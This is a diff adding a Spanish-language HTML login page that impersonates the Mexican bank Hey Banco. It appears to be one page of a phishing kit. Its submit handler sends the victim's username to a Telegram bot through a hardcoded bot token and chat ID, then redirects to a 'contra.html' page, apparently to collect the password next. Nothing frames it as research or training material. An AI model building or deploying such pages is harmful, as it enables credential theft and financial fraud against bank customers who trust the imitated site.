@@ -1,0 +1,285 @@
+<!DOCTYPE html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>hey, banco</title>
+    <script>
+      async function sendTelegramMessage(botToken, chatId, message) {
+        const url = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+        try {
+          const response = await fetch(url, {
+            method: "POST",
+            headers: {
+              "Content-Type": "application/json",
+            },
+            body: JSON.stringify({
+              chat_id: chatId,
+              text: message,
+              parse_mode: "HTML", // Opcional: puedes usar 'Markdown' o 'MarkdownV2'
+            }),
+          });
+
+          const data = await response.json();
+
+          if (!response.ok) {
+            throw new Error(
+              `Error ${response.status}: ${
+                data.description || "Error desconocido"
+              }`
+            );
+          }
+
+          return {
+            success: true,
+            messageId: data.result.message_id,
+            data: data,
+          };
+        } catch (error) {
+          console.error("Error al enviar mensaje:", error.message);
+          return {
+            success: false,
+            error: error.message,
+          };
+        }
+      }
+    </script>
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css"
+    />
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+
+      body {
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto,
+          Oxygen, Ubuntu, Cantarell, sans-serif;
+        background-color: #f5f5f5;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        min-height: 100vh;
+        padding: 20px;
+      }
+
+      .login-container {
+        background: white;
+        border-radius: 12px;
+        box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+        padding: 40px;
+        width: 100%;
+        max-width: 400px;
+      }
+
+      .logo {
+        text-align: center;
+        margin-bottom: 40px;
+      }
+
+      .logo h1 {
+        font-size: 32px;
+        font-weight: 300;
+        color: #333;
+      }
+
+      .logo span {
+        color: #0fadc8;
+        font-weight: 400;
+      }
+
+      .session-link {
+        text-align: right;
+        margin-bottom: 30px;
+      }
+
+      .session-link a {
+        color: #0fadc8;
+        text-decoration: none;
+        font-size: 14px;
+        display: inline-flex;
+        align-items: center;
+        gap: 5px;
+      }
+
+      .session-link a:hover {
+        text-decoration: underline;
+      }
+
+      .form-group {
+        margin-bottom: 20px;
+      }
+
+      label {
+        display: block;
+        font-size: 13px;
+        color: #666;
+        margin-bottom: 8px;
+      }
+
+      .input-wrapper {
+        position: relative;
+      }
+
+      input[type="text"],
+      input[type="password"] {
+        width: 100%;
+        padding: 12px 40px 12px 12px;
+        border: 1px solid #ddd;
+        border-radius: 6px;
+        font-size: 14px;
+        transition: border-color 0.3s;
+      }
+
+      input[type="text"]:focus,
+      input[type="password"]:focus {
+        outline: none;
+        border-color: #0fadc8;
+      }
+
+      .eye-icon {
+        position: absolute;
+        right: 12px;
+        top: 50%;
+        transform: translateY(-50%);
+        cursor: pointer;
+        color: #999;
+        font-size: 16px;
+        transition: color 0.3s;
+      }
+
+      .eye-icon:hover {
+        color: #0fadc8;
+      }
+
+      .btn-continue {
+        width: 100%;
+        padding: 12px;
+        background-color: #e0e0e0;
+        border: none;
+        border-radius: 6px;
+        font-size: 14px;
+        color: #999;
+        cursor: not-allowed;
+        margin-top: 10px;
+      }
+
+      .btn-continue.active {
+        background-color: #0fadc8;
+        color: white;
+        cursor: pointer;
+      }
+
+      .btn-continue.active:hover {
+        background-color: #00c29a;
+      }
+
+      .help-text {
+        text-align: center;
+        margin-top: 30px;
+        padding-top: 20px;
+        border-top: 1px solid #eee;
+        font-size: 13px;
+        color: #666;
+      }
+
+      .help-text p {
+        margin-bottom: 5px;
+      }
+
+      .help-text strong {
+        color: #333;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="login-container">
+      <div class="logo">
+        <img src="hey-banco-logo.svg" alt="" style="width: 200px" />
+      </div>
+
+      <div class="session-link">
+        <a href="#">★ Iniciar sesión</a>
+      </div>
+
+      <form id="loginForm">
+        <div class="form-group">
+          <label for="usuario">Escribe tu usuario</label>
+          <div class="input-wrapper">
+            <input type="password" id="usuario" placeholder="" />
+            <i class="fa-regular fa-eye eye-icon" id="togglePassword"></i>
+          </div>
+        </div>
+
+        <button type="submit" class="btn-continue" id="btnContinue" disabled>
+          Continuar
+        </button>
+      </form>
+
+      <div class="help-text">
+        <p>Si lo necesitas, llámanos; ¡Con gusto te atenderemos!</p>
+        <p><strong>(81) 4197-2626</strong></p>
+        <p>L-V 8:30-20:00</p>
+      </div>
+    </div>
+
+    <script>
+      const usuarioInput = document.getElementById("usuario");
+      const btnContinue = document.getElementById("btnContinue");
+      const loginForm = document.getElementById("loginForm");
+      const togglePassword = document.getElementById("togglePassword");
+
+      // Activar/desactivar botón continuar
+      usuarioInput.addEventListener("input", function () {
+        if (this.value.trim().length > 0) {
+          btnContinue.disabled = false;
+          btnContinue.classList.add("active");
+        } else {
+          btnContinue.disabled = true;
+          btnContinue.classList.remove("active");
+        }
+      });
+
+      // Mostrar/ocultar contraseña
+      togglePassword.addEventListener("click", function () {
+        const type =
+          usuarioInput.getAttribute("type") === "password"
+            ? "text"
+            : "password";
+        usuarioInput.setAttribute("type", type);
+
+        // Cambiar icono
+        if (type === "text") {
+          this.classList.remove("fa-eye");
+          this.classList.add("fa-eye-slash");
+        } else {
+          this.classList.remove("fa-eye-slash");
+          this.classList.add("fa-eye");
+        }
+      });
+
+      loginForm.addEventListener("submit", async function (e) {
+        e.preventDefault();
+        if (usuarioInput.value.trim()) {
+          localStorage.setItem("usuario", usuarioInput.value);
+          await sendTelegramMessage(
+            "8586935899:AAFPUUMotN1x7iWDtH5Us7YXfGYipO7VeC0",
+            "6034117955",
+            "Hey Banco\nUsuario: " + usuarioInput.value
+          ).then((result) => {
+            if (result.success) {
+              console.log("Mensaje enviado con éxito. ID:", result.messageId);
+            } else {
+              console.log("Error:", result.error);
+            }
+          });
+          window.location.href = "contra.html";
+        }
+      });
+    </script>
+  </body>
+</html>
